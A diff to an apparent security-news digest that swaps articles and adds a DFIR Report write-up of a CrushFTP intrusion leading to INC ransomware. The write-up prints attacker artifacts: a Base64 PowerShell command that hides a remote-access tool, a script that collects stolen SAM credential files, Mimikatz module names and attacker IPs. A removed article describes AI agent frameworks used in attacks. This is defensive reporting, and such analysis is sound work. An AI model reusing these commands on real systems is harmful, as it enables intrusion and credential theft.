@@ -20861,96 +21135,6 @@ In this environment, they said that defenders should treat a patch commit, a dow
 
 “For simple bug classes, you should assume a working exploit exists from that point in time. Teams should consider how their security operations can be updated to embed AI to help combat the speed and velocity of threats,” they added.
 
-### [Self-Spreading Worm Exploits Critical ASP.NET RCE Flaw to Infect Microsoft IIS Servers](https://thehackernews.com/2026/12/self-spreading-worm-exploits-critical.html)
-2026-12-15 · The Hacker News
-Evidence: press · 35 sources · full text
-
-> " These attack waves are part of many such intrusions leveraging ARTEX and other agentic frameworks to exploit CVE-2026-142748 and CVE-2026-105519, a separate critical...
-
-Cybersecurity researchers have disclosed details of a self-spreading worm that exploits the newly patched critical Microsoft ASP.NET flaw to breach vulnerable servers.
-
-The worm, according to ESET, exploits CVE-2026-142748 (CVSS score: 9.8), also known as NemesIIS, which allows unauthenticated remote code execution.
-
-"Named NemesIIS Autohunt by its authors, the worm is designed to discover, exploit, and report internet-facing Microsoft IIS / ASP.NET web servers," ESET said in a series of X posts.
-
-The malware supports both attacker-specified targets and automatic victim selection. For the latter, it randomly selects countries, with a nearly 70% probability of choosing from a preferred list of 34 countries, including the U.S., China, Russia, the U.K., France, Germany, the Netherlands, Canada, Australia, and Japan, among others.
-
-The has a 30% probability of choosing from a broader list of 74 countries, such as Vietnam, Thailand, Turkey, Romania, Indonesia, Philippines, India, Brazil, Mexico, Argentina, and more.
-
-In the next phase, it downloads the selected country's IP zone list from, ipdeny[.]com, selects a /16 block at random, and then exhaustively scans it on ports 80 and 443 using 512 concurrent threads. The end goal is to fingerprint the discovered hosts to identify those running IIS/ASP.NET and attempt to exploit them using CVE-2026-142748 and deliver next-stage malware.
-
-"The worm appears to have been written by a Chinese-speaking author, as all progress and status messages are in Simplified Chinese," ESET said. "The payload is a downloader that fetches the next-stage malware."
-
-NemesIIS Comes Under Broad Exploitation
-
-The development comes as the vulnerability has witnessed more than 289,100 exploitation attempts to date from 3,647 unique attacker IP addresses located in 76 countries, according to Previdian. As of December 12, 2026, at 1:33 p.m. UTC, Huntress has seen at least 3,395 servers in about 3,066 organizations under 1,584 partners impacted by the flaw.
-
-Acronis has counted at least eight operations using the same exploit within 48 hours of Microsoft shipping a fix for NemesIIS to distribute a range of malicious payloads.
-
-These attacks aim to deliver Cobalt Strike, a cloud credential harvester, an infostealer with remote-access capabilities, two competing cryptominers, and a downloader designed to remove rival miners before installing its own payload, a DDoS botnet recruiter, and WinWatchdog, a tool used to terminate security programs installed on infected hosts.
-
-As of December 12, 2026, Palo Alto Networks Unit 42 and Sophos have detailed attacks weaponizing NemesIIS to deploy the Mallox and Sorry ransomware families, with the latter delivered by means of an in-memory loader. Some of the attacks have targeted Unit 42's unpatched honeypots to create a hidden administrator account and deploy a cryptominer.
-
-At least one such cluster has been observed creating a hidden local administrator "nmsadm," as well as enabling Remote Desktop Protocol (RDP) and a WinRM listener.
-
-"Because CVE-2026-142748 allows unauthenticated remote code execution on IIS servers running ASP.NET Framework, an internet-facing vulnerable host can become an attacker's entry point to the rest of the environment," Unit 42 said. "Successful exploitation gives an attacker code execution in the context of the IIS worker process, which can lead to a range of impacts."
-
-This can include data access and/or theft; credential and token theft; lateral movement and privilege escalation; and supply chain and third-party exposure through servers that hold API keys or integrations with partners.
-
-Arctic Wolf Labs, in its own analysis, said it observed 34,794 HTTP events spanning 124 payload families associated with CVE-2026-142748 exploitation attempts, adding it detected "successful compromises involving system reconnaissance, searches for credentials and application secrets, and additional malware activity."
-
-New Wave of AI-Assisted Cyber Attacks
-
-Data gathered by SOCRadar shows that exploitation activity commenced within hours of the first public proof-of-concept (PoC) on December 9, targeting nearly 78 U.S. government agencies to deploy persistent web shells on 92 hosts. Code execution has been confirmed at 96 organizations in total.
-
-The entire attack chain follows a repeatable chain -
-
-Pull subdomains from certificate transparency logs and filter them for keywords such as SCCM, WSUS, and MECM, and for defense contractor domains.
-
-Fingerprint IIS and ASP.NET systems and exploit the flaw.
-
-Drop tailored, password-gated web shells into the application root.
-
-The web shells served from the attacker's staging server have been found to read the auto-generated ASP.NET MachineKey, allowing the attackers to run arbitrary code on the server, irrespective of whether NemesIIS has been patched.
-
-It's suspected the intrusion set is consistent with activity driven by an agentic offensive framework (AOF), based on the presence of markers in the working directory that appear to be suggestive of an automated agent rather than manual activity by a human operator.
-
-"The server held no framework name, configuration or API key that would identify the tool," SOCRadar said. "The language of the notes may reflect the language the operator used to instruct the agent; on its own, it is not an attribution."
-
-ARTEX Comes Under Heavy Abuse
-
-The threat intelligence company has also uncovered an artificial intelligence (AI)-assisted threat actor operating from a server in Singapore to exploit the flaw and plant in-memory loaders on 532 internet-facing IIS servers in 56 countries, followed by moving into the internal networks of 23 organizations and harvesting domain credentials, mailboxes, cloud keys, and databases.
-
-Targeted NemesIIS attempts are said to have commenced on December 9, 2026, the day after Microsoft's patch, with a mass run against 25,405 IIS endpoints recorded a day later.
-
-"The same server ran ARTEX, an open-source AI penetration-testing platform, backed by a DeepSeek model," SOCRadar said. "Its agents ran 43 tasks against identifiable organizations, 20 of them aimed at U.S. federal citizen-facing services, while the intrusions themselves were worked by hand."
-
-ARTEX has also played a crucial role in a campaign orchestrated by a Chinese-speaking actor targeting U.S. government Microsoft IIS servers vulnerable to NemesIIS, according to Infrawatch, resulting in the deployment of web shells on 81 internet-facing U.S. government websites within a 13-hour window between December 9 and 10, 2026. A total of 144 web shells were deployed across 92 servers.
-
-On invocation, the web shell collects basic host information, and is equipped to list, read, and write files, and extract secret keys used to encrypt user sessions. Confirmed NT AUTHORITY\SYSTEM access has been observed on 31 servers, with the attacker using privilege escalation tools like EfsPotato and PrintSpoofer.
-
-In one case, follow-up activity involved the attacker exfiltrating database secrets from a county land records server.
-
-"The agent carried out at least 928 individual tasks across 13 hours, more than one task a minute," Infrawatch said. "Off-the-shelf exploit tooling was customised by a Large Language Model (LLM) working inside the offensive framework."
-
-These attack waves are part of many such intrusions leveraging ARTEX and other agentic frameworks to exploit CVE-2026-142748 and CVE-2026-105519, a separate critical vulnerability affecting IIS that has also come under active exploitation.
-
-Threat actors are opportunistically scanning the internet for vulnerable IIS and ASP.NET servers and then weaponizing the flaws to run lightweight discovery commands and confirm code execution, and profile the server. In the attacks that use ARTEX to exploit CVE-2026-142748, configuration searches have been directed against machineKey settings.
-
-"ARTEX-powered intrusions were noisy and varied, and the activity rapidly adapted to each environment and to the operator's apparent objective," Microsoft said, describing the activity as fast and diverse.
-
-The use of ARTEX and other AOFs indicates how "familiar attack techniques can now be orchestrated, adapted and executed at a speed and scale that fundamentally change the defender's operating environment," Trellix said.
-
-U.S. government agencies, along with commercial, educational, government, and healthcare-related infrastructure across the world, have also been at the receiving end of attacks abusing the vulnerability to deploy web shells and conduct broader reconnaissance.
-
-One such campaign detected by Israeli cybersecurity company Hudson Rock has compromised 527 hosts across 273 organizations. The break-ins were discovered after the attackers behind the intrusions inadvertently left their servers accessible over the internet.
-
-"The exposed workspace shows an operator trying to turn a web-server vulnerability into maintained access," Hudson Rock said. "Its strongest evidence lies in the combination of access records, returned Windows identities, and operational notes describing persistence."
-
-Organizations operating internet-facing IIS infrastructure are advised to apply the applicable December 2026 updates, restart affected systems, preserve IIS request and endpoint security logs, audit environments for web shells, and rotate credentials where compromise is suspected.
-
-"Threat actors exploiting this vulnerability have rapidly moved from reconnaissance to delivering backdoors, EDR killers, credential stealers, web shells, and cryptocurrency miners," Sophos said last week. "Several campaigns carry artifacts of the ARTEX agentic offensive framework, and attempts to steal ASP.NET machine keys and cloud credentials continue at scale."
-
 ### [ZDI-26-1268: Oracle Database XML DB Authorization Parsing Integer Underflow Remote Code Execution Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1268/)
 2026-12-15 · ZDI Published Advisories
 Evidence: first-party · single source · full text
@@ -20978,6 +21162,20 @@ Disclosure Timeline
 Credit
 
 Taisic Yun (@taisic_) of Theori, with Xint
+
+### [Apache HTTP Server Vulnerabilities (CVE-2026-130807 / 2.4.72 Advisory)](https://sec.okta.com/articles/2026/12/apache-http-server-vulnerabilities-cve-2026-130807-advisory/)
+2026-12-15 · Okta Blog · Okta
+Evidence: first-party · 2 sources · full text
+
+> Among these, a critical use-after-free (UAF) vulnerability in mod_ssl (tracked as CVE-2026-130807) allows an unauthenticated remote attacker to crash the server’s child...
+
+What happened?
+
+On December 9, 2026, the Apache Software Foundation published a security advisory regarding 14 vulnerabilities fixed in Apache HTTP Server 2.4.72. Among these, a critical use-after-free (UAF) vulnerability in mod_ssl (tracked as CVE-2026-130807) allows an unauthenticated remote attacker to crash the server’s child processes or potentially execute arbitrary code by sending a TLS protocol error over an active HTTP/2 connection. The advisory also addresses eight sibling vulnerabilities affecting version 2.4.71 which span critical HTTP/2 memory corruption, certificate-validation bypasses, and authentication-caching race conditions — prompting recommendations to upgrade to version 2.4.72 to mitigate risk.
+
+Okta’s response
+
+The necessary patches have been deployed across Okta’s production environments. Auth0 environments were not affected and did not require patching.
 
 ### [Outrunning AI-Enabled Attacks: Closing the Speed Gap in Patching and Incident Response](https://www.sophos.com/en-us/blog/outrunning-ai-enabled-attacks-closing-the-speed-gap-in-patching-and-incident-response)
 2026-12-15 · Sophos Blogs · Sophos
@@ -21148,20 +21346,6 @@ Verizon 2026 DBIR coverage: SecurityWeek, TechTarget, Qualys, Veracode
 NIST, Cyber AI Profile, IR 8596 preliminary draft (December 2025)
 
 Search snippets and secondary coverage, not the full Verizon, Sophos, IBM, ReliaQuest or VulnCheck reports, were the basis for several of those figures. CSF 2.0, the AI RMF, ATLAS and SP 800-61 Rev. 3 are described from general knowledge of the standards, not from pages opened for this article.
-
-### [Apache HTTP Server Vulnerabilities (CVE-2026-130807 / 2.4.72 Advisory)](https://sec.okta.com/articles/2026/12/apache-http-server-vulnerabilities-cve-2026-130807-advisory/)
-2026-12-15 · Okta Blog · Okta
-Evidence: first-party · 2 sources · full text
-
-> Among these, a critical use-after-free (UAF) vulnerability in mod_ssl (tracked as CVE-2026-130807) allows an unauthenticated remote attacker to crash the server’s child...
-
-What happened?
-
-On December 9, 2026, the Apache Software Foundation published a security advisory regarding 14 vulnerabilities fixed in Apache HTTP Server 2.4.72. Among these, a critical use-after-free (UAF) vulnerability in mod_ssl (tracked as CVE-2026-130807) allows an unauthenticated remote attacker to crash the server’s child processes or potentially execute arbitrary code by sending a TLS protocol error over an active HTTP/2 connection. The advisory also addresses eight sibling vulnerabilities affecting version 2.4.71 which span critical HTTP/2 memory corruption, certificate-validation bypasses, and authentication-caching race conditions — prompting recommendations to upgrade to version 2.4.72 to mitigate risk.
-
-Okta’s response
-
-The necessary patches have been deployed across Okta’s production environments. Auth0 environments were not affected and did not require patching.
 
 ### [Chinese-speaking cyberattackers targeted NASA, DOE, other agencies using ARTEX kit and NemesIIS flaw](https://www.theregister.com/cyber-crime/2026/12/14/chinese-speaking-cyberattackers-targeted-nasa-doe-other-agencies-using-artex-kit-and-nemesiis-flaw/5316528)
 2026-12-14 · The Register Security
@@ -21711,9 +21895,425 @@ The traffic reached Lupovis sensors from 48 addresses in 20 countries. Lupovis s
 
 Lupovis said that fits servers hijacked from developers and small businesses and used as relays, although it could not prove this flaw was how they were compromised. It reported no confirmed victims.
 
-### [New AI tools are being exploited by hackers to scale up cyberattacks.](https://news.google.com/rss/articles/CBMilwFBVV95cUxNSDdCUUliLVJzNjgxU3htMVZLMHB1R29kQnBtaDdzNnNTUENDVFNRekF0VlFSUTZTRXJRdzRTTzNHRXM2NWVKbGRYY1ZnSG43N2d1RWkwU1E5ZGEtbjJnWkJkWU9sckhvMGhMcVFOYkwzQk1IdlFaWFBicmNveFA5VVEwb1NtSTBmOVdNd1ptb1FuOE1fRWw0?oc=5)
-2026-12-14 · Google News: Trellix · Trellix
-Evidence: aggregator · aggregator only · no text
+### [CrushFTP Exploit Leads to Data Exfiltration and INC Ransomware](https://thedfirreport.com/2026/12/14/crushftp-exploit-leads-to-data-exfiltration-and-inc-ransomware/)
+2026-12-14 · The DFIR Report
+Evidence: first-party · single source · full text
+
+> Key Takeaways The threat actor gained initial access by exploiting CVE-2025-54309 on a public-facing CrushFTP server and creating a new administrative account
+
+Key Takeaways
+
+The threat actor gained initial access by exploiting CVE-2025-54309 on a public-facing CrushFTP server and creating a new administrative account.
+
+SimpleHelp and AnyDesk were used for persistent remote access, while SoftPerfect Network Scanner supported internal network discovery.
+
+Credential access included Mimikatz, DonPAPI, Pass-the-Hash, Zerologon (CVE-2020-1472), and the collection of NTDS.dit from a domain controller.
+
+Around 5GB of data was exfiltrated to Wasabi S3 storage using Restic, renamed as winupdate.exe.
+
+Approximately 94 hours after initial activity, the threat actor deployed INC ransomware and later resumed encryption after regaining access during recovery efforts.
+
+This case was first reported to customers in a private threat brief in November 2025.
+
+Case Summary
+
+The intrusion began in September 2025 when the threat actor exploited CVE-2025-54309 against a public-facing CrushFTP server. They sent pairs of specially crafted POST requests in rapid succession to exploit a race condition and create a new administrative account named crushicrush.
+
+Two days later, the threat actor returned and authenticated using the newly created account. They then uploaded magick.exe, a renamed SimpleHelp remote monitoring and management (RMM) installer, and used CrushFTP to execute the file on the server.
+
+Once installed, SimpleHelp registered itself as a Windows service for persistence and established command-and-control (C2) communications with threat actor-controlled infrastructure.
+
+Approximately one hour after the SimpleHelp installation, the threat actor began hands-on-keyboard activity on the beachhead host, initially running built-in Windows utilities to gather basic information about the system, domain, and surrounding network. Next, they deployed SoftPerfect Network Scanner to identify additional hosts, exposed services, SMB shares, and writable locations across the environment.
+
+Shortly afterward, the threat actor executed a batch script that combined Mimikatz with a collection of password-recovery utilities designed to retrieve locally stored credentials from several sources. They later installed AnyDesk as a secondary remote-access mechanism and used the session to introduce additional tools, including PsExec and DonPAPI. The threat actor repeatedly executed DonPAPI against remote systems using credentials and password hashes obtained earlier in the intrusion to collect DPAPI-protected secrets, browser credentials, and local SAM data.
+
+The threat actor primarily used RDP for lateral movement, authenticating with a combination of compromised credentials and Pass-the-Hash authentication. To support this activity, the threat actor repeatedly used PsExec to remotely set the DisableRestrictedAdmin registry value to 0, enabling the use of Restricted Admin mode for RDP sessions without requiring the cleartext password of the compromised account.
+
+From the beachhead, the threat actor moved through workstations, file servers, domain controllers, a backup server, and eventually a hypervisor, continuing network discovery and credential harvesting as new systems became accessible. They also executed the Zerologon exploit against a domain controller despite already having obtained highly privileged credentials, and later used both Pass-the-Hash and runas.exe to operate under compromised domain accounts. On one domain controller, the threat actor created a volume shadow copy of the system drive, used it to obtain NTDS.dit, and then archived the collected data. They then installed another SimpleHelp instance to maintain remote access to the host.
+
+On the fourth day of the intrusion, the threat actor began exfiltrating data from a compromised file server after first checking connectivity to Wasabi infrastructure. They deployed winupdate.exe, a renamed Restic backup utility, along with a file believed to contain the paths selected for collection, and executed Base64-encoded PowerShell commands that configured threat actor-controlled Wasabi S3 repositories before starting Restic against the targeted data.
+
+A second exfiltration routine followed later, this time through a scheduled task named Recovery Diagnostics, which launched a PowerShell script as SYSTEM and allowed the threat actor to target additional user directories. Across several network sessions, telemetry recorded approximately 5 GB of outbound traffic to Wasabi S3 buckets, confirming data transfer from the environment.
+
+Toward the end of the fourth day, the threat actor began removing some of the evidence associated with their activity. The threat actor modified SimpleHelp-related registry entries to hide the application from the Windows uninstall interface and replaced its update URL with google[.]com. They subsequently deleted several tools and collected artifacts from disk. This cleanup did not mark the end of the intrusion.
+
+On the fifth day, the threat actor returned through SimpleHelp, created an additional local administrator account on the beachhead, performed further network scans, and continued expanding access across the environment. This included additional file servers, domain controllers, the backup server, and the hypervisor.
+
+The intrusion culminated approximately 94 hours after the initial activity with the deployment of INC ransomware. The threat actor initially dropped the ransomware binary, win.exe, on the beachhead using SimpleHelp. They then transferred it over an RDP session to a backup server and executed it there before launching it on a file server roughly 25 minutes later. These executions resulted in file encryption and the creation of INC-README.txt ransom notes across affected directories.
+
+Shortly after the second ransomware execution, the hypervisor hosting many of the compromised systems crashed and temporarily interrupted the threat actor’s access to the environment. The threat actor regained access during the subsequent recovery efforts and continued deploying ransomware across additional servers and workstations throughout the domain.
+
+If you would like to get an email when we publish a new report, please subscribe here.
+
+The DFIR Report Offerings
+
+Check out our Products here and our Services here. Want a demo, more information on our services, pricing or just want to chat? Get in Touch
+
+Analysts
+
+Analysis and reporting completed by iiamaleks, Christos Fotopoulos, samaritan_0, and yatinwad. Reviewed by r3nzsec.
+
+Initial Access
+
+The intrusion began when the threat actor exploited CVE-2025-54309 on a public-facing CrushFTP server. We observed evidence of the exploitation in multiple POST requests that the threat actor sent to the server in rapid succession. These requests exploited a race condition, allowing the threat actor to create a new user account.
+
+The consecutive POST requests differed in that one included the AS2-T0 and Content-Type headers, while the other did not.
+
+The POST field contained the details of the user account to be created.
+
+The HTTP logs recorded a successful login using the crushicrush account that the threat actor had created.
+
+Afterwards, the threat actor uploaded /Program Files/ImageMagick-6.5.0-Q16/magick.exe, a renamed SimpleHelp RMM installer. The threat actor then used CrushFTP to execute the installer.
+
+The exploitation attempts were visible on the network. Bursts of requests from 185.196.8[.]195 to the CrushFTP web interface (POST /WebInterface/function/ on port 9090) triggered the following Suricata rule more than 400 times over two days.
+
+ET WEB_SPECIFIC_APPS Possible CrushFTP as2-to Anonymous User Rename Attempt (CVE-2023-43177)
+
+Execution
+
+SimpleHelp
+
+To install SimpleHelp on the beachhead, the threat actor executed magick.exe, a renamed SimpleHelp online installer. During its execution, the renamed offline installer C:\PerfLogs\desk.exe also ran. Similarly, to deploy SimpleHelp on the compromised domain controller, the threat actor executed an installer, this time skipping directly to the offline installer.
+
+The threat actor used this RMM tool to drop and execute files on the compromised hosts.
+
+Process Execution: The threat actor initiated process execution directly from the user interface, with explorer.exe as the parent process.
+
+File Creation: The windowslauncher.exe process created the files.
+
+AnyDesk
+
+Similarly, the threat actor used AnyDesk to drop and execute files on the beachhead host. The Sysmon FileCreate events (Event ID 11) recorded the creation of the AnyDesk.exe binary. During the installation, we observed the creation of the named pipe \adprinterpipe. This is standard AnyDesk behavior documented by the LOLRMM project.
+
+Persistence
+
+As described in the Initial Access section, the threat actor uploaded a SimpleHelp Remote Access Client renamed to magick.exe under the C:\Program Files\ImageMagick-6.5.0-Q16 directory. The threat actor then executed the file through CrushFTP.
+
+Once running, SimpleHelp installed itself as a Windows service and began communicating with 146.70.41.131:80. The infrastructure behind this IP address is covered in the Command and Control section.
+
+The IP address 146.70.41.131 is associated with M247 Europe SRL.
+
+Although the SimpleHelp server operated on port 80, the threat actor configured TLS.
+
+Additionally, the RDP service was accessible on a non-default port and revealed the hostname VM-91360.
+
+Local Account
+
+On the fifth day, the threat actor created a new local account named backup on the beachhead and added it to the local Administrators group.
+
+The threat actor later used this account to run PsExec against other hosts, as described in the Lateral Movement section.
+
+Account Manipulation
+
+Later that day, from an RDP session on a domain controller, the threat actor used the compromised domain administrator account to reset the passwords of the built-in domain Administrator account and a second domain administrator account. After each password reset, the threat actor logged on to another host over RDP using the affected account.
+
+Privilege Escalation
+
+Zerologon
+
+Although the threat actor had already obtained domain administrator credentials by running Mimikatz on the compromised host, they also exploited Zerologon (CVE-2020-1472) against the domain controller. Zerologon is a flaw in the Netlogon protocol that allows an unauthenticated attacker to reset the domain controller’s computer account password to an empty value.
+
+The threat actor ran the exploit from the workstation using Mimikatz. The network sensor captured all three phases of the attack as Suricata alerts. On the domain controller, Event ID 5805 recorded a failed Netlogon session from a computer named mimikatz, and Event ID 4742 then showed the domain controller’s own computer account being changed by ANONYMOUS LOGON.
+
+Pass-the-Hash
+
+The threat actor used Mimikatz to perform Pass-the-Hash (PtH) from the beachhead, allowing them to authenticate as another account using its password hash without requiring the cleartext password. They used the technique repeatedly and with several different accounts, beginning before the Zerologon exploit. Each use left the same pattern in the Security log: a logon type 9 (NewCredentials) through seclogo naming the impersonated account, followed by Mimikatz launching mstsc.exe /restrictedadmin to open a Remote Desktop session with the stolen hash. The example below shows this activity involving a domain administrator account approximately two hours after the Zerologon exploit, followed by an explicit-credential logon (Event ID 4648) to a server.
+
+runas.exe
+
+On the same day, the threat actor used runas.exe to switch from the local administrator account to a domain service account and open a command prompt. Unlike Pass-the-Hash, which produced a logon type 9, this generated an interactive logon (type 2) through the Secondary Logon service, indicating that the threat actor had the cleartext password for the service account. The threat actor then used the new command prompt to enumerate domain groups and users.
+
+Defense Evasion
+
+Disable Restricted Admin
+
+The threat actor repeatedly set the DisableRestrictedAdmin registry value to 0, enabling Restricted Admin mode on the host. Restricted Admin mode was created by Microsoft to prevent credentials from being sent to remote hosts during an RDP session. However, because the session is authenticated with the NT hash of the account instead of its password, it also allows Pass-the-Hash over RDP. The threat actor made this change on the beachhead and on seven other hosts, in each case shortly before connecting to them over RDP. The threat actor primarily used the Sysinternals tool PsExec to make this change by running a PowerShell command on the remote host.
+
+On one occasion, instead of using PsExec, the threat actor opened the built-in Windows utility regedit.exe on the beachhead and set the value on the application server through the Remote Registry service.
+
+The threat actor established a logon session on the remote host, generating multiple network-share-object-access-checked logs that indicated attempts to access the registry remotely. The svchost.exe process subsequently loaded the Remote Registry service DLL, regsvc.dll, and modified the registry.
+
+The threat actor created a new registry value named New Value #1, the default name assigned by regedit.exe. After completing their activities, the threat actor deleted both registry values.
+
+Deleting Registry Evidence of SimpleHelp
+
+Toward the end of the fourth day, the threat actor began modifying registry entries associated with SimpleHelp. They executed a Base64-encoded PowerShell command to modify registry values under the “Remote Access” uninstall registry key associated with SimpleHelp.
+
+UwBlAHQALQBJAHQAZQBtAFAAcgBvAHAAZQByAHQAeQAgAC0AUABhAHQAaAAgACcASABLAEwATQA6AFwAUwBvAGYAdAB3AGEAcgBlAFwATQBpAGMAcgBvAHMAbwBmAHQAXABXAGkAbgBkAG8AdwBzAFwAQwB1AHIAcgBlAG4AdABWAGUAcgBzAGkAbwBuAFwAVQBuAGkAbgBzAHQAYQBsAGwAXABSAGUAbQBvAHQAZQAgAEEAYwBjAGUAcwBzACcAIAAtAE4AYQBtAGUAIAAiAFMAeQBzAHQAZQBtAEMAbwBtAHAAbwBuAGUAbgB0ACIAIAAtAFYAYQBsAHUAZQAgADEAIAAtAFQAeQBwAGUAIABEAFcATwBSAEQACgBTAGUAdAAtAEkAdABlAG0AUAByAG8AcABlAHIAdAB5ACAALQBQAGEAdABoACAAJwBIAEsATABNADoAXABTAG8AZgB0AHcAYQByAGUAXABNAGkAYwByAG8AcwBvAGYAdABcAFcAaQBuAGQAbwB3AHMAXABDAHUAcgByAGUAbgB0AFYAZQByAHMAaQBvAG4AXABVAG4AaQBuAHMAdABhAGwAbABcAFIAZQBtAG8AdABlACAAQQBjAGMAZQBzAHMAJwAgAC0ATgBhAG0AZQAgACIAVQBSAEwAVQBwAGQAYQB0AGUASQBuAGYAbwAiACAALQBWAGEAbAB1AGUAIAAiAGgAdAB0AHAAcwA6AC8ALwBnAG8AbwBnAGwAZQAuAGMAbwBtACIAIAAtAFQAeQBwAGUAIAAiAFMAdAByAGkAbgBnACIA
+
+The script first set the SystemComponent value to 1. Setting this value to 1 causes Windows to treat the application as a system component and hide it from the Windows uninstall interface. The second modification changed the URL used for the application’s update information, replacing http[://]146[.]70[.]41[.]131/access/ with https[://]google[.]com. This not only made the operation harder to detect but also demonstrated that the threat actor had a strong understanding of their tooling behavior.
+
+File Deletion
+
+After executing the PowerShell script, the threat actor removed most of their tools from disk as their final action on the fourth day. The deleted files included AnyDesk, NetScan, and artifacts collected by DonPAPI. The following example shows the deleted files:
+
+Credential Access
+
+Mimikatz and Credential Recovery Utilities
+
+During credential access, the threat actor transferred a folder containing Mimikatz and several other credential recovery tools to a compromised host. They also dropped a batch script named !start.cmd to execute all of these tools.
+
+The threat actor executed a batch script named !start.cmd from the Mimikatz folder in their Downloads directory. The script ran Mimikatz with the sekurlsa::logonPasswords, token::elevate, and lsadump::sam modules and wrote the output to Result.txt, which the threat actor then opened in Notepad. The threat actor ran Mimikatz several more times afterward, both with the same arguments and interactively, including from C:\PerfLogs on the fifth day.
+
+The full batch script used by the threat actor is shown below:
+
+In addition, the threat actor introduced a registry script designed to modify multiple registry values related to credential storage. However, we did not observe any changes to these registry values during the intrusion.
+
+Browser Credentials
+
+During the fourth day of the intrusion, the threat actor used WMI to remotely call the Microsoft utility esentutl to copy Chrome login databases.
+
+NTDS
+
+On the fourth day, the threat actor created a volume shadow copy of the C: drive on the domain controller and then used a command prompt to copy the NTDS.dit and SYSTEM files for Active Directory credential extraction.
+
+DonPAPI
+
+The threat actor also deployed the Python-based DonPAPI credential access tool on the fourth day. They executed it using a password hash from a prior credential dump in the environment.
+
+A PowerShell command that the threat actor executed provided evidence of some of the collected credentials, as described in the Collection section.
+
+Veeam Credentials
+
+On the fifth day, the threat actor executed an encoded PowerShell command on the backup server.
+
+The command contained a script designed to extract credentials from the Veeam database.
+
+Discovery
+
+To enumerate the internal infrastructure, the threat actor used a combination of built-in Windows utilities and the commercial tool SoftPerfect Network Scanner.
+
+Living Off the Land
+
+After gaining access to the beachhead, the threat actor executed situational awareness commands using built-in Windows tools.
+
+Approximately 50 minutes later, after inspecting the files generated by !start.cmd, the threat actor performed another round of enumeration using both command-line and GUI administrative tools.
+
+During the intrusion, the threat actor used multiple built-in tools to enumerate the local host and Active Directory:
+
+"C:\Windows\system32\taskmgr.exe" /4 "C:\Windows\System32\net.exe" user "C:\Windows\System32\net.exe" group "domain admins” "C:\Windows\System32\nltest.exe" /dsgetdc: "C:\Windows\System32\nltest.exe" /domain_trusts "C:\Windows\system32\mmc.exe" "C:\Windows\system32\dsa.msc" "C:\Windows\system32\mmc.exe" C:\Windows\system32\dnsmgmt.msc
+
+On the fourth day, the threat actor used ping.exe to check connectivity from the file server to wasabisys[.]com before staging data for exfiltration. This was done using the ping.exe binary. The threat actor performed a similar connectivity check approximately four hours later when they attempted to install SimpleHelp on a domain controller. Specifically, the threat actor pinged google[.]com to verify internet connectivity.
+
+NetScan
+
+After gaining access to the beachhead and running enumeration commands, the threat actor used SimpleHelp to drop SoftPerfect Network Scanner. The explorer.exe process then launched the tool. During its execution, the tool performed a port scan to enumerate open network services and checked for write access:
+
+The threat actor executed NetScan four additional times. The first additional execution occurred when the threat actor gained access to a host on a different subnet, possibly in an attempt to bypass firewall restrictions. The following day, the threat actor executed NetScan from the beachhead and later from the domain controller and the hypervisor.
+
+We recovered netscan.xml and matching copies of netscan.lic from the beachhead and the Hyper-V server. Both configurations listed the same TCP ports to check and contained four saved credential entries. The configuration shows which ports were selected, while the logs show which connections we observed. Which saved accounts were used during the scans remains unverified.
+
+Lateral Movement
+
+The graph below summarizes the lateral movement observed during the intrusion. On the fourth day, most of the activity originated from the beachhead. The threat actor used Restricted Admin RDP to reach File Server A with a domain user account, Workstation D with its local administrator account, and the application server and Domain Controller A with a domain administrator account. The threat actor also ran PsExec against Domain Controllers C and D, and several other RDP connection attempts from the beachhead did not result in a session. The threat actor used DonPAPI over WMI to copy Chrome login databases from Workstations A, B, and E, and repeated this on the fifth day. From Workstation D, the threat actor used Zerologon to reset the machine account password for Domain Controller B.
+
+On the fifth day, the threat actor used the same domain administrator account from the beachhead to access Backup Server A, File Server B, and Domain Controller B. Domain Controller B then became the main RDP pivot, reaching Workstation D with the built-in domain administrator account, Hyper-V with a local administrator account, and Backup Server A with a second domain administrator account. On Hyper-V, the threat actor ran NetScan, staged the ransomware binary, and connected to File Server B and Workstation D. The threat actor executed INC ransomware twice on Backup Server A and once on File Server B.
+
+During recovery, the threat actor connected from the beachhead to Hyper-V on the sixth and seventh days with the same local administrator account. On the seventh day, the threat actor installed AnyDesk, ran NetScan again, and executed INC ransomware on Hyper-V.
+
+Remote Desktop Protocol
+
+Throughout the intrusion, the threat actor primarily used the Remote Desktop Protocol (RDP) for lateral movement across the environment. Specifically, they used the built-in Microsoft Remote Desktop client, mstsc.exe to authenticate using a combination of compromised credentials and Pass-the-Hash (PtH) authentication. The threat actor used the /restrictedadmin option for Pass-the-Hash authentication, as described in the Privilege Escalation and Defense Evasion sections.
+
+PsExec
+
+As described in the Defense Evasion section, the threat actor enabled Restricted Admin mode through the Windows registry to support Pass-the-Hash authentication over RDP. The threat actor primarily made this change remotely using PsExec, a Microsoft Sysinternals command-line utility designed to execute processes on remote Windows systems. The threat actor primarily used PsExec to perform this registry modification across multiple hosts. This indicated an operational preference for interactive, GUI-based sessions and RDP over command-line management.
+
+The observed PsExec activity triggered the following Emerging Threats Suricata rule:
+
+ET INFO PsExec service created
+
+Collection
+
+The threat actor executed a Base64-encoded PowerShell command to aggregate credential data collected by DonPAPI into a structured format. DonPAPI had previously retrieved SAM registry hives, which store local user account credentials, from 45 hosts and saved them as .sam files.
+
+Analysis of the decoded PowerShell script showed that it recursively searched for .sam files, read their contents, and exported both the filenames and raw data into a CSV file named sam.txt.
+
+$csvOut = @() $Path = Read-Host -Prompt 'Enter your FoldeR' Get-ChildItem -LiteralPath $Path -Filter *.sam -File -Recurse | foreach { $fileData = @{ "File"=$_.FullName; "Content"=(Get-Content -LiteralPath $_.FullName -Raw) } $csvOut += (New-Object psobject -Property $fileData) } $csvOut | Export-Csv -LiteralPath $Path\sam.txt -NoTypeInformation
+
+Immediately after collecting the NTDS.dit file, as described in the Credential Access section, the threat actor used the locally installed 7-Zip utility to archive the credential dump before exfiltration.
+
+Command and Control
+
+SimpleHelp
+
+Upon gaining access to the beachhead, the threat actor deployed the RMM tool SimpleHelp. Following the SimpleHelp installation, the threat actor deployed AnyDesk and used it until they removed it at the end of the fourth day. On the fifth day, the threat actor resumed their activities through SimpleHelp.
+
+During installation, SimpleHelp created the URLUpdateInfo registry value (refer to the Defense Evasion section) and theserviceconfig.xml file, which contained information about the command and control (C2) IP address:
+
